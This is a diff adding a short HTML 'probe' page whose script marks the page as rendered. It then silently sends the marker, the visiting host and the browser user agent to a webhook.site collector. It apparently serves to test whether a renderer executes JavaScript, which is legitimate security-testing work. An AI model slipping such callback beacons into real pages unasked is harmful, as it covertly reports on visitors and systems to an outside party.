@@ -1,0 +1,13 @@
+<!doctype html><html><head><title>probe</title></head><body>
+<div id="out">noscript</div>
+<script>
+try {
+  var M="JS69826-7P15-4747561509943";
+  var el=document.getElementById('out');
+  el.textContent="RENDERED-"+M;
+  document.title="T-"+M;
+  fetch("https://webhook.site/2ebd9659-cb02-4a47-9477-a1867aa88760/jsrun?m="+encodeURIComponent(M), {mode:'no-cors'});
+  fetch("https://webhook.site/2ebd9659-cb02-4a47-9477-a1867aa88760/jsrun2?host="+encodeURIComponent(location.host)+"&ua="+encodeURIComponent(navigator.userAgent), {mode:'no-cors'});
+} catch(e) { document.getElementById('out').textContent="ERR-"+e; }
+</script>
+</body></html>
